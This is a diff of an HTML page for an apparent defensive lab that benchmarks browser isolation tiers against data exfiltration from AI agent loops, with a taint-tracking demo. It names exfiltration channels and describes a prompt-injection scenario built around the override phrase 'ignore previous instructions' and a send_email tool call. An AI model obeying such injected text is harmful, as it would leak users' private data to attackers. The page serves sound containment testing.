@@ -4,7 +4,7 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <title>Agent Containment Lab — 7-Tier Sandbox, Connection-Allowlist &amp; Taint Bench</title>
-  <meta name="description" content="Interactive conformance suite testing 13+ browser exfiltration probes across 7 isolation tiers including WICG Connection-Allowlist, Proxy/WeakSet taint tracking, and connect-src 'none' private enclaves.">
+  <meta name="description" content="Interactive conformance suite testing 16 browser exfiltration and boundary probes across 7 isolation tiers including WICG Connection-Allowlist, Proxy/WeakSet taint tracking, and connect-src 'none' private enclaves.">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Newsreader:opsz,wght@6..72,500;6..72,600&display=swap" rel="stylesheet">
@@ -25,7 +25,7 @@
       </div>
       <h1>Agent Containment Lab</h1>
       <p class="hero-thesis">
-        <strong>What this explores:</strong> Same-Origin Policy separates origins, not untrusted text processed inside first-party agent loops. Execute live exfiltration probes across seven containment architectures—including CSP Level 3, Dedicated Workers, and WICG <code>Connection-Allowlist</code>—and cross-check every packet against a Cloudflare SQLite Durable Object collector.
+        <strong>Problem &amp; Hypothesis:</strong> Same-Origin Policy separates origins, not untrusted text processed inside first-party agent loops. Opaque sandbox iframes paired with HTTP egress locks (<code>Connection-Allowlist</code> or strict CSP) or explicit taint tracking block exfiltration from untrusted text, whereas standard Same-Origin Policy and <code>allow-scripts allow-same-origin</code> iframes fail completely.
       </p>
     </div>
   </header>
@@ -34,58 +34,626 @@
     <!-- Intentional synthetic host DOM marker used solely by Tier 1 & Tier 2 sandbox-collapse demonstrations -->
     <span class="hidden" data-host-secret="SYNTHETIC_HOST_DOM_SECRET_8812">synthetic-host-canary</span>
 
-    <section class="why-callout" aria-label="Why this lab exists and what it is useful for">
+    <section class="why-callout" aria-label="Hypothesis, verification signals, and starting steps">
       <div class="why-callout-grid">
         <div class="why-callout-item">
-          <span class="why-label">Why this exists</span>
-          <p>The browser Same-Origin Policy keeps different websites separate, not untrusted text pulled into your own page or AI agent loop. When injected text runs as first-party script or triggers browser fetches, classic origin boundaries do not stop secret data from leaving.</p>
+          <span class="why-label">Confirm signal</span>
+          <p>All simulated exfiltration channels (<code>fetch</code>, <code>sendBeacon</code>, <code>&lt;img&gt;</code>, CSS <code>url()</code>, WebRTC ICE, 302 redirects) record zero hits on the Cloudflare SQLite Durable Object <code>CanarySession</code> under strict containment tiers.</p>
         </div>
         <div class="why-callout-item">
-          <span class="why-label">What it is good for</span>
-          <p>Benchmarking which real browser isolation layers (sandboxed iframes, strict CSP, isolated Workers, Chrome <code>Connection-Allowlist</code> headers, Proxy/WeakMap taint tracking, and Zero-Egress enclaves) actually stop exfiltration against a real Cloudflare Durable Object canary collector.</p>
+          <span class="why-label">Falsify signal</span>
+          <p>A DNS prefetch, WebRTC candidate, CSS fetch, redirect, or misconfigured sandbox combination delivers a canary token to the Durable Object collector despite an active containment tier.</p>
         </div>
         <div class="why-callout-item">
           <span class="why-label">What to try first</span>
-          <p>Click <strong>Run All 7 Tiers</strong> to watch unsealed runs leak while sealed tiers fail cleanly, then open the <strong>2. Proxy/WeakSet Taint Runtime</strong> tab to trace tainted secret propagation across transforms.</p>
+          <p>Click <strong>Run All 7 Tiers</strong> below to compare unsealed tiers that deliver canary hits against sealed tiers that block outbound requests, then open <strong>2. Proxy/WeakSet Taint Runtime</strong> to inspect provenance tracking across transforms.</p>
         </div>
       </div>
     </section>
+
     <nav class="lab-jump-bar" aria-label="Quick section navigation">
-      <a class="jump-pill jump-pill-code" href="#developer-code">&lt;/&gt; Code &amp; Page Setup</a>
-      <a class="jump-pill jump-pill-demo" href="#live-demo">&#9654; Skip to Live Interactive Demo</a>
+      <a class="jump-pill jump-pill-demo" href="#live-demo">&#9654; Live Interactive Demo</a>
+      <a class="jump-pill jump-pill-code" href="#developer-code">&lt;/&gt; How This Is Set Up</a>
     </nav>
-    <section id="developer-code" class="dev-blueprint" aria-label="Developer code and future of web development blueprint">
+
+    <div id="live-demo" class="live-demo-anchor" tabindex="-1"></div>
+
+    <nav class="tabs" role="tablist" aria-label="Containment modules">
+      <button type="button" class="tab-btn" role="tab" aria-selected="true" data-tab="conformance">1. 7-Tier Egress Conformance Suite</button>
+      <button type="button" class="tab-btn" role="tab" aria-selected="false" data-tab="taint">2. Proxy/WeakSet Taint Runtime</button>
+      <button type="button" class="tab-btn" role="tab" aria-selected="false" data-tab="enclave">3. Zero-Egress Private Enclave</button>
+      <button type="button" class="tab-btn" role="tab" aria-selected="false" data-tab="allowlist">4. Connection-Allowlist Lab (WICG)</button>
+    </nav>
+
+    <!-- TAB 1 -->
+    <section id="tab-conformance" role="tabpanel">
+      <div class="concept-grid" aria-label="Tab 1 problem, goal, and execution model">
+        <article class="concept-card">
+          <div class="concept-eyebrow">1. The Problem</div>
+          <h3>Same-Origin Policy Is Not a Prompt Boundary</h3>
+          <p>SOP blocks cross-origin reads, but any script or HTML fragment executing inside a first-party origin can call <code>fetch()</code>, <code>sendBeacon()</code>, images, CSS URLs, and WebSockets back to same-origin endpoints—and <code>sandbox="allow-scripts allow-same-origin"</code> collapses iframe isolation completely.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">2. The Goal</div>
+          <h3>Measure 7 Isolation Tiers Side by Side</h3>
+          <p>Compare no sandbox, collapsed sandbox, opaque null-origin frames, CSP <code>default-src 'none'</code>, DOM-less Dedicated Workers, and Chrome 152+ WICG <code>Connection-Allowlist</code> headers against an identical 16-vector probe suite.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">3. How Verification Works</div>
+          <h3>Client JS vs. Edge Durable Object</h3>
+          <p>Each tier mounts a fresh sandboxed harness, fires DOM and network probes in parallel, and posts client results via <code>postMessage()</code>. The page then queries a Cloudflare SQLite Durable Object to confirm whether any network request actually left the browser.</p>
+        </article>
+      </div>
+
+      <div class="guide-band">
+        <div class="panel panel-flush">
+          <h2>How This Works &amp; 4 Things To Try</h2>
+          <p class="lead">Each tier executes probes across DOM access, <code>fetch</code>, <code>sendBeacon</code>, <code>&lt;img&gt;</code>, CSS <code>url()</code>, <code>prefetch</code>, <code>WebSocket</code>, <code>EventSource</code>, 302 redirects, and WebRTC. Results cross-check client observations with the Durable Object collector.</p>
+          <ol class="experiments-list">
+            <li>
+              <strong>Observe sandbox collapse:</strong> Run Tier 2 (<code>allow-scripts allow-same-origin</code>) to read <code>parent.document</code> and <code>parent.localStorage</code>.
+              <button type="button" class="exp-inline-btn" data-quick-tier="2">Run Tier 2</button>
+            </li>
+            <li>
+              <strong>Compare Opaque Frame vs CSP Lockdown:</strong> Tier 3 blocks DOM reads while leaking via network; Tier 4 enforces CSP <code>default-src 'none'</code>.
+              <button type="button" class="exp-inline-btn" data-quick-tier="3">Run Tier 3</button>
+              <button type="button" class="exp-inline-btn" data-quick-tier="4">Run Tier 4</button>
+            </li>
+            <li>
+              <strong>Test DOM-less Worker CSP:</strong> Tier 5 executes in a Dedicated Worker with no <code>document</code> global and HTTP <code>connect-src 'none'</code>.
+              <button type="button" class="exp-inline-btn" data-quick-tier="5">Run Tier 5</button>
+            </li>
+            <li>
+              <strong>Test WICG Connection-Allowlist:</strong> Tier 6 sends <code>Connection-Allowlist: ()</code> (no CSP); Tier 7 permits ONLY <code>/api/canary/.../fetch</code> while blocking all other vectors and redirects.
+              <button type="button" class="exp-inline-btn" data-quick-tier="6">Run Tier 6</button>
+              <button type="button" class="exp-inline-btn" data-quick-tier="7">Run Tier 7</button>
+            </li>
+          </ol>
+        </div>
+
+        <div class="panel panel-flush">
+          <h2>Live Boundary Architecture</h2>
+          <p class="lead">Status indicators update after each run to show whether host DOM/storage and edge network boundaries held.</p>
+          <div class="diagram-wrap">
+            <svg id="arch-svg" viewBox="0 0 560 190" width="100%" aria-label="Containment boundary architecture">
+              <defs>
+                <marker id="arrow" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                  <path d="M 0 1 L 10 5 L 0 9 z" fill="#78716c" />
+                </marker>
+              </defs>
+              <rect x="10" y="34" width="142" height="118" rx="6" fill="#ffffff" stroke="#cfc8b8" stroke-width="1.5" />
+              <text x="81" y="58" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#161614">Host Document</text>
+              <text x="81" y="78" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">data-host-secret</text>
+              <text x="81" y="95" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">localStorage token</text>
+              <rect id="diag-dom-pill" x="24" y="114" width="114" height="24" rx="4" fill="#faf8f4" stroke="#cfc8b8" />
+              <text id="diag-dom-text" x="81" y="130" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">DOM idle</text>
+
+              <line x1="154" y1="92" x2="198" y2="92" stroke="#78716c" stroke-width="1.5" marker-end="url(#arrow)" />
+
+              <rect id="diag-box-box" x="202" y="22" width="166" height="142" rx="6" fill="#eff6ff" stroke="#1d4ed8" stroke-width="1.5" />
+              <text id="diag-tier-title" x="285" y="45" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#1e3a8a">Selected Tier</text>
+              <text id="diag-tier-sub" x="285" y="63" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#1d4ed8">Select a tier below</text>
+              <text x="285" y="90" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">16 egress/DOM probes</text>
+              <text x="285" y="108" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">ReportingObserver</text>
+              <text x="285" y="126" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">postMessage() summary</text>
+
+              <line x1="370" y1="92" x2="412" y2="92" stroke="#78716c" stroke-width="1.5" marker-end="url(#arrow)" />
+
+              <rect x="416" y="34" width="134" height="118" rx="6" fill="#ffffff" stroke="#cfc8b8" stroke-width="1.5" />
+              <text x="483" y="58" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#161614">Edge Collector</text>
+              <text x="483" y="76" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">SQLite Durable Object</text>
+              <text x="483" y="92" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">/api/canary/:runId</text>
+              <rect id="diag-net-pill" x="428" y="114" width="110" height="24" rx="4" fill="#faf8f4" stroke="#cfc8b8" />
+              <text id="diag-net-text" x="483" y="130" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9.5" fill="#57534e">0 DO hits</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div id="ca-support-banner" class="notice-banner hidden"></div>
+
+      <div class="workspace-split">
+        <div class="workspace-main">
+          <div class="panel">
+            <div class="controls">
+              <button type="button" id="btn-run-all-tiers" class="action">Run All 7 Tiers</button>
+              <button type="button" id="btn-clear-events" class="secondary">Clear Collector</button>
+              <button type="button" id="btn-export-json" class="secondary">Export JSON Matrix</button>
+              <span id="conformance-status" class="lead inline-status-text">Ready. Pick a tier or run all seven.</span>
+            </div>
+
+            <div class="tier-strip" id="tier-cards"></div>
+
+            <div class="controls controls-between mt-sm">
+              <div>
+                <h3 class="heading-tight">7-Tier Run Summary &amp; Probe Matrix</h3>
+                <p class="lead no-margin">Click any tier pill to filter rows. Left column = client JS observation; Right column = whether HTTP/WS traffic arrived at the Durable Object.</p>
+              </div>
+              <label class="filter-label" for="matrix-tier-filter">
+                Filter rows:
+                <select id="matrix-tier-filter" aria-label="Filter matrix by tier">
+                  <option value="all">All Tiers (1–7)</option>
+                  <option value="1">Tier 1: Unrestricted</option>
+                  <option value="2">Tier 2: Collapsed</option>
+                  <option value="3">Tier 3: Opaque Frame</option>
+                  <option value="4">Tier 4: Opaque + CSP</option>
+                  <option value="5">Tier 5: Locked Worker</option>
+                  <option value="6">Tier 6: Allowlist ()</option>
+                  <option value="7">Tier 7: Scoped Allowlist</option>
+                </select>
+              </label>
+            </div>
+
+            <div class="tier-summary-strip" id="tier-summary-strip" aria-label="Per-tier summary status"></div>
+
+            <div class="table-wrap">
+              <table>
+                <thead>
+                  <tr>
+                    <th>Tier</th>
+                    <th>Vector</th>
+                    <th>Client Observation</th>
+                    <th>Edge Durable Object</th>
+                  </tr>
+                </thead>
+                <tbody id="matrix-tbody">
+                  <tr><td colspan="4" class="muted-cell">No probes executed yet.</td></tr>
+                </tbody>
+              </table>
+            </div>
+          </div>
+
+          <div class="panel">
+            <h3>Mounted Sandbox Frame</h3>
+            <p class="lead">HTML tiers mount live below so interactive vectors such as the user-gesture <code>window.open()</code> probe can be tested directly.</p>
+            <div class="sandbox-viewport" id="frame-mount">
+              <div class="muted-note">Select any tier to mount its execution frame.</div>
+            </div>
+          </div>
+        </div>
+
+        <aside class="inspector-pane" aria-label="Code and HTTP wire inspector">
+          <h2>Code &amp; Wire Inspector</h2>
+          <p class="inspector-sub">Live HTTP headers returned by the Cloudflare Worker plus containment markup and Durable Object capture rows. <a class="inspector-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/worker.ts" target="_blank" rel="noopener">View src/worker.ts</a></p>
+
+          <details class="wire-section" name="wire-conformance" open>
+            <summary>1. Live HTTP Response Headers (/api/inspect/tier/<span id="inspect-tier-num">2</span>)</summary>
+            <pre id="inspect-headers-pre" class="code-view">Loading tier inspection headers...</pre>
+          </details>
+
+          <details class="wire-section" name="wire-conformance">
+            <summary>2. Sandbox Mount &amp; Probe Code Executing Inside Tier</summary>
+            <pre id="inspect-code-pre" class="code-view"></pre>
+          </details>
+
+          <details class="wire-section" name="wire-conformance">
+            <summary>3. Edge Durable Object &amp; Reporting-Endpoints Feed (<span id="do-count">0</span>)</summary>
+            <pre id="collector-feed" class="code-view">No events recorded for this session Run ID yet.</pre>
+          </details>
+        </aside>
+      </div>
+    </section>
+
+    <!-- TAB 2 -->
+    <section id="tab-taint" class="hidden" role="tabpanel">
+      <div class="concept-grid" aria-label="Taint engine problem, goal, and mechanics">
+        <article class="concept-card">
+          <div class="concept-eyebrow">1. Why Sandboxes Alone Are Not Enough</div>
+          <h3>Privileged Host Loops Still Handle Untrusted Data</h3>
+          <p>Once an orchestrator reads text from a web page, email, or webhook response into its context window, no iframe sandbox stops the orchestrator itself from forwarding those bytes into privileged tools like <code>send_email</code> or <code>external_fetch</code>.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">2. The Goal (CaMeL Information Flow)</div>
+          <h3>Separate Data Provenance From Control Flow</h3>
+          <p>Modeled on DeepMind's CaMeL architecture, every ingested object or string is recorded with a trust label in the session: <code>trusted</code> (user goal, local keys) or <code>tainted_web</code> (external documents). Any derived output combining a tainted input inherits <code>tainted_web</code> automatically.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">3. How Proxy + WeakSet + WeakMap Work</div>
+          <h3>Recursive Object Wrapping &amp; String Lineage</h3>
+          <p>Untrusted objects and JSON are wrapped in an ES <code>Proxy</code> whose <code>get</code> trap recursively wraps child objects, recording each reference in a private <code>WeakSet</code> (<code>#taintedObjects</code>) and <code>WeakMap</code> (<code>#objectMeta</code>). Strings are tracked in a provenance <code>Map</code> with substring checks until a typed <code>Declassifier</code> clears them.</p>
+        </article>
+      </div>
+
+      <div class="guide-band">
+        <div class="panel panel-flush">
+          <h2>How Information-Flow Taint Tracking Works</h2>
+          <p class="lead">Select a preset flow below or edit the untrusted document text live. Inspect how <code>derive()</code> propagates taint to tool parameters, how <code>callSink()</code> throws <code>TaintSecurityError</code>, and when <code>STRICT_SUMMARY_DECLASSIFIER</code> clears benign stripped text.</p>
+          <ol class="experiments-list">
+            <li><strong>Try <code>Nested Untrusted JSON</code> (Proxy + WeakSet + WeakMap):</strong> Reading <code>fetched.metadata</code> traverses a recursive <code>Proxy</code> trap, tagging the child object so webhook arguments remain blocked unless declassified.</li>
+            <li><strong>Toggle the Declassifier on Prompt Injection:</strong> In <em>Hidden Prompt Injection</em>, enabling <code>STRICT_SUMMARY_DECLASSIFIER</code> inspects the untrusted text and still denies execution because <code>ignore previous instructions</code> / <code>send_email</code> appear.</li>
+            <li><strong>Edit the Untrusted Document Input below:</strong> Insert <code>send_email</code> into the benign article, or remove it from the injection sample, to observe the provenance engine update live.</li>
+          </ol>
+        </div>
+
+        <div class="panel panel-flush">
+          <h2>Information-Flow Provenance Diagram</h2>
+          <div class="diagram-wrap">
+            <svg viewBox="0 0 560 165" width="100%" aria-label="Taint tracking flow">
+              <defs>
+                <marker id="arrow2" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                  <path d="M 0 1 L 10 5 L 0 9 z" fill="#78716c" />
+                </marker>
+              </defs>
+              <rect x="10" y="18" width="130" height="52" rx="6" fill="#dcfce7" stroke="#15803d" />
+              <text x="75" y="40" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#14532d">markTrusted()</text>
+              <text x="75" y="57" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#15803d">user_goal / secret</text>
+
+              <rect x="10" y="90" width="130" height="52" rx="6" fill="#fee2e2" stroke="#b91c1c" />
+              <text x="75" y="112" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#7f1d1d">readUntrusted()</text>
+              <text x="75" y="129" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">WeakSet + Proxy tag</text>
+
+              <line x1="142" y1="44" x2="195" y2="75" stroke="#78716c" stroke-width="1.5" marker-end="url(#arrow2)" />
+              <line x1="142" y1="116" x2="195" y2="85" stroke="#b91c1c" stroke-width="1.5" marker-end="url(#arrow2)" />
+
+              <rect x="198" y="48" width="144" height="64" rx="6" fill="#ffffff" stroke="#cfc8b8" />
+              <text x="270" y="70" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#161614">derive() / declassify()</text>
+              <text x="270" y="88" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">Taint propagates</text>
+              <text x="270" y="102" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#1d4ed8">until Policy validates</text>
+
+              <line x1="344" y1="80" x2="394" y2="80" stroke="#78716c" stroke-width="1.5" marker-end="url(#arrow2)" />
+
+              <rect x="398" y="48" width="150" height="64" rx="6" fill="#eff6ff" stroke="#1d4ed8" />
+              <text x="473" y="70" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#1e3a8a">callSink(payload)</text>
+              <text x="473" y="88" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">Tainted -&gt; Throw</text>
+              <text x="473" y="102" text-anchor="middle" font-family="JetBrains Mono, monospace" font-size="9" fill="#15803d">Clean -&gt; Execute</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="workspace-split">
+        <div class="panel">
+          <h2>Live Data-Flow &amp; Execution Trace</h2>
+          <div class="controls">
+            <label for="scenario-select"><strong>Scenario:</strong></label>
+            <select id="scenario-select"></select>
+            <label class="check" for="toggle-declassifier">
+              <input type="checkbox" id="toggle-declassifier">
+              Route through <code>STRICT_SUMMARY_DECLASSIFIER</code>
+            </label>
+            <button type="button" id="btn-run-taint" class="action">Execute Flow</button>
+          </div>
+
+          <div class="taint-flow-grid" aria-label="Live taint inputs and payload inspection">
+            <div class="taint-box">
+              <div class="taint-box-hdr">
+                <strong>Trusted Inputs</strong>
+                <span class="badge badge-ok">trusted</span>
+              </div>
+              <pre id="taint-trusted-pre" class="code-view compact-code"></pre>
+            </div>
+
+            <div class="taint-box">
+              <div class="taint-box-hdr">
+                <label for="taint-doc-input"><strong>Untrusted External Input (Editable)</strong></label>
+                <button type="button" id="btn-reset-taint-doc" class="exp-inline-btn no-margin">Reset</button>
+              </div>
+              <textarea id="taint-doc-input" class="taint-textarea"></textarea>
+            </div>
+
+            <div class="taint-box">
+              <div class="taint-box-hdr">
+                <strong>Payload Reaching Sink</strong>
+                <span id="taint-payload-badge" class="badge badge-warn">pending</span>
+              </div>
+              <pre id="taint-payload-pre" class="code-view compact-code"></pre>
+            </div>
+          </div>
+
+          <div id="taint-mechanism-wrap" class="mb-sm">
+            <span id="taint-mechanism-badge" class="mechanism-pill"></span>
+          </div>
+
+          <div id="taint-summary" class="mb-md"></div>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th>Step</th>
+                  <th>Op</th>
+                  <th>Binding / Sink</th>
+                  <th>Status</th>
+                  <th>Provenance / Policy Decision</th>
+                </tr>
+              </thead>
+              <tbody id="taint-tbody"></tbody>
+            </table>
+          </div>
+        </div>
+
+        <aside class="inspector-pane" aria-label="Taint engine code inspector">
+          <h2>Live Engine Code</h2>
+          <p class="inspector-sub">Source executed by <code>runScenario()</code> in <a class="inspector-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/lib/taint-engine.js" target="_blank" rel="noopener">public/lib/taint-engine.js</a>.</p>
+          <pre id="taint-code-pre" class="code-view"></pre>
+        </aside>
+      </div>
+    </section>
+
+    <!-- TAB 3 -->
+    <section id="tab-enclave" class="hidden" role="tabpanel">
+      <div class="concept-grid" aria-label="Private enclave problem, goal, and mechanism">
+        <article class="concept-card">
+          <div class="concept-eyebrow">1. The Problem</div>
+          <h3>"On-Device" Models Share Same-Origin Egress</h3>
+          <p>Running inference locally via WebGPU, WebNN, or Chrome built-in APIs keeps weights local, but if the inference UI runs inside your main origin, an injected markdown image or <code>fetch()</code> call can still leak private local records over HTTP.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">2. The Goal</div>
+          <h3>Seal Sensitive Inputs Inside Zero-Egress Compute</h3>
+          <p>Keep local computation able to transform private ledgers and pass non-sensitive outputs back over <code>postMessage()</code> while preventing outbound network connections from the compute frame.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">3. How Comparison A vs. B Works</div>
+          <h3>Unisolated Host vs. Dual-Locked Enclave</h3>
+          <p>Comparison A fires an injection fetch straight from the host page—which succeeds (HTTP 200 to Durable Object). Comparison B loads <code>/enclave/sealed</code> inside <code>sandbox="allow-scripts"</code> with CSP <code>connect-src 'none'; img-src 'none'</code> plus <code>Connection-Allowlist: ()</code>.</p>
+        </article>
+      </div>
+
+      <div class="guide-band">
+        <div class="panel panel-flush">
+          <h2>How Sealed Zero-Egress Enclaves Work</h2>
+          <p class="lead">To run model inference over private client records while remaining resilient against prompt injection, the inference frame combines CSP <code>connect-src 'none'</code> + <code>img-src 'none'</code> + <code>form-action 'none'</code> alongside <code>Connection-Allowlist: ()</code> for defense in depth.</p>
+          <ol class="experiments-list">
+            <li><strong>Inspect client AI capabilities:</strong> Check what local hardware and built-in model APIs (WebGPU, WebNN, Prompt API, Summarizer) your current browser exposes.</li>
+            <li><strong>Leak from an unisolated context:</strong> Click <em>Simulate Injection in Standard Context</em> and verify an entry arrives in the Edge Collector.</li>
+            <li><strong>Trigger injection inside <code>/enclave/sealed</code>:</strong> Click <em>Execute Exfiltration Probe</em> inside the dark enclave iframe below—CSP intercepts both <code>fetch()</code> and <code>&lt;img&gt;</code> in real time.</li>
+          </ol>
+        </div>
+
+        <div class="panel panel-flush">
+          <h2>Live Browser AI &amp; Memory Surface</h2>
+          <div id="capability-grid" class="cap-grid"></div>
+        </div>
+      </div>
+
+      <div class="workspace-split">
+        <div class="workspace-main">
+          <div class="panel">
+            <h3>Comparison A: Standard Unisolated Same-Origin Page</h3>
+            <p class="lead">Same-Origin Policy permits first-party <code>fetch()</code> and beacon calls carrying sensitive data back to the edge canary collector.</p>
+            <div class="controls">
+              <button type="button" id="btn-unsealed-probe" class="action">Simulate Injection in Standard Context</button>
+            </div>
+            <pre id="unsealed-log" class="code-view">Ready. Click above to fire an uncontained fetch() from host origin.</pre>
+          </div>
+
+          <div class="panel">
+            <h3>Comparison B: Sealed Zero-Egress Frame (<code>/enclave/sealed</code>)</h3>
+            <p class="lead">Mounted with <code>sandbox="allow-scripts"</code> plus HTTP CSP and <code>Connection-Allowlist: ()</code> blocking outbound connections.</p>
+            <div id="enclave-mount"></div>
+          </div>
+        </div>
+
+        <aside class="inspector-pane" aria-label="Enclave HTTP header inspector">
+          <h2>Enclave Policy &amp; Headers</h2>
+          <p class="inspector-sub">Exact response headers emitted by <code>sealedEnclaveHeaders()</code> in <a class="inspector-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/headers.ts" target="_blank" rel="noopener">src/headers.ts</a>.</p>
+          <pre id="enclave-headers-pre" class="code-view"></pre>
+        </aside>
+      </div>
+    </section>
+
+    <!-- TAB 4 -->
+    <section id="tab-allowlist" class="hidden" role="tabpanel">
+      <div class="concept-grid" aria-label="Connection-Allowlist problem, goal, and grammar">
+        <article class="concept-card">
+          <div class="concept-eyebrow">1. The Problem</div>
+          <h3>CSP Leaves Blind Spots Across Egress Channels</h3>
+          <p>Traditional CSP relies on per-resource directives (<code>connect-src</code>, <code>img-src</code>, <code>style-src</code>) that do not govern channels such as <code>dns-prefetch</code>, top/popup navigations, or WebRTC STUN ICE discovery.</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">2. The Goal</div>
+          <h3>One Deny-by-Default Pre-Connection Firewall</h3>
+          <p>WICG <code>Connection-Allowlist</code> evaluates every outbound connection in Chrome's Network Service against an RFC 9651 structured-field allowlist of URLPatterns (enabled by default in Chrome 152+).</p>
+        </article>
+        <article class="concept-card">
+          <div class="concept-eyebrow">3. How Each Probe Is Isolated</div>
+          <h3>Clean Per-Run Tagging &amp; ReportingObserver</h3>
+          <p>Each click runs probes inside a uniquely tagged <code>/sandbox/allowlist</code> frame, captures <code>connection-allowlist</code> violation reports, and checks the Durable Object strictly for that run's tag.</p>
+        </article>
+      </div>
+
+      <div class="guide-band">
+        <div class="panel panel-flush">
+          <h2>WICG Connection Allowlists vs. CSP</h2>
+          <p class="lead">CSP enforces egress per resource type (<code>connect-src</code>, <code>img-src</code>, <code>style-src</code>) and misses channels like <code>dns-prefetch</code> and navigations. <a href="https://wicg.github.io/connection-allowlists" target="_blank" rel="noopener">Connection Allowlists</a> (<a href="https://chromestatus.com/feature/5175745573945344" target="_blank" rel="noopener">Chrome Status 5175745573945344</a>) replace directive sprawl with one pre-connection RFC 9651 allowlist header.</p>
+          <div class="breadcrumb-links compact-links">
+            <a href="https://github.com/WICG/connection-allowlists" target="_blank" rel="noopener">WICG Repo</a>
+            <a href="https://source.chromium.org/chromium/chromium/src/+/main:docs/connection_allowlist_design.md" target="_blank" rel="noopener">Chromium Design Doc</a>
+            <a href="https://docs.google.com/document/d/1B3LERUObjVDAKBNLpdIxbk8LC96rWUn1q8vtP9pPIuA/edit?usp=sharing" target="_blank" rel="noopener">Proposal Explainer</a>
+          </div>
+          <ol class="experiments-list">
+            <li><strong>Test Empty Allowlist <code>()</code>:</strong> Blocks every network request including 302 redirects and WebRTC unless <code>Connection-Allowlist</code> is inactive in the current engine.</li>
+            <li><strong>Scope 1 Endpoint via URLPattern:</strong> Switch Preset to <em>Scoped URLPattern (/fetch only)</em> to permit <code>/api/canary/.../fetch</code> while blocking beacons, images, WebSockets, and redirects.</li>
+            <li><strong>Toggle Report-Only &amp; Redirects:</strong> Switch between enforcing <code>Connection-Allowlist</code> and <code>Connection-Allowlist-Report-Only</code> to inspect <code>ReportingObserver</code> events.</li>
+          </ol>
+        </div>
+
+        <div class="panel panel-flush">
+          <h2>Pre-Connection Chokepoint Architecture</h2>
+          <div class="diagram-wrap">
+            <svg viewBox="0 0 560 175" width="100%" aria-label="CSP vs Connection-Allowlist chokepoint">
+              <rect x="8" y="14" width="248" height="146" rx="6" fill="#ffffff" stroke="#cfc8b8" />
+              <text x="132" y="34" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#161614">CSP Level 3 (Fragmented Rules)</text>
+              <text x="20" y="56" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">fetch / WS / Beacon -&gt; connect-src</text>
+              <text x="20" y="74" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">&lt;img&gt; / CSS url()  -&gt; img-src / style</text>
+              <text x="20" y="92" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">window.open()       -&gt; unblocked by default</text>
+              <text x="20" y="110" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">dns-prefetch        -&gt; leaks outside connect-src</text>
+              <text x="20" y="128" font-family="JetBrains Mono, monospace" font-size="9" fill="#b91c1c">WebRTC STUN ICE     -&gt; outside CSP network dirs</text>
+
+              <rect x="272" y="14" width="280" height="146" rx="6" fill="#eff6ff" stroke="#1d4ed8" stroke-width="1.5" />
+              <text x="412" y="34" text-anchor="middle" font-family="Inter, sans-serif" font-size="11" font-weight="700" fill="#1e3a8a">Connection-Allowlist (RFC 9651 Chokepoint)</text>
+              <text x="284" y="56" font-family="JetBrains Mono, monospace" font-size="9" fill="#1d4ed8">Connection-Allowlist: (response-origin);</text>
+              <text x="284" y="72" font-family="JetBrains Mono, monospace" font-size="9" fill="#1d4ed8">  report-to=ca-endpoint</text>
+              <text x="284" y="96" font-family="Inter, sans-serif" font-size="9.5" font-weight="600" fill="#14532d">Single evaluation prior to connection:</text>
+              <text x="284" y="114" font-family="JetBrains Mono, monospace" font-size="9" fill="#57534e">fetch · imgs · preloads · dns-prefetch ·</text>
